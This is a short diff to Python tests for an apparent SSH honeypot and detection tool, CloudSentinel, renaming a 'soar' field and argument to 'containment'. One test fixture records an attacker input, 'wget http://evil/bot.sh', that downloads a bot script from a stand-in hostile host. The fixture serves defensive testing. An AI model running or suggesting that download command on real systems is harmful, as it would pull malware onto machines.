@@ -116,7 +116,7 @@ async def test_webhook_disabled_and_payload() -> None:
             "src_ip": "1.2.3.4",
             "cloudsentinel_risk_score": 80,
             "cloudsentinel_mitre_techniques": ["T1105"],
-            "cloudsentinel_soar_action": "iptables_block",
+            "cloudsentinel_containment_action": "iptables_block",
             "username": "root",
             "input": "wget http://evil/bot.sh",
         }
@@ -200,7 +200,7 @@ def test_server_session_methods(monkeypatch: pytest.MonkeyPatch) -> None:
     server = CloudSentinelSSHServer(
         settings=settings,
         pipeline=SimpleNamespace(),
-        soar=SimpleNamespace(),
+        containment=SimpleNamespace(),
         hassh_dna=SimpleNamespace(),
         limiter=ConnectionLimiter(),
     )
